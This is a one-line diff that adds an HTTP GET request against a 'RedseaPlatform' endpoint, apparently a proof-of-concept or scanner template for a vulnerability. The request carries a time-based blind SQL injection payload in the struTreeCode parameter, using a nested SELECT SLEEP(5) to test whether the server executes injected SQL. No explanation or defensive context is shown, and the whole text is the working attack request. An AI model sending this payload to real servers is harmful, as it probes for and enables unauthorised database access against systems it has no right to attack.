@@ -1,0 +1,1 @@
+GET /RedseaPlatform/BossIndex.mob?method=getNewStaffJoin&struTreeCode='+AND+(SELECT+3266+FROM+(SELECT(SLEEP(5)))ShXk)+AND+'qmyT'='qmyT HTTP/1.1
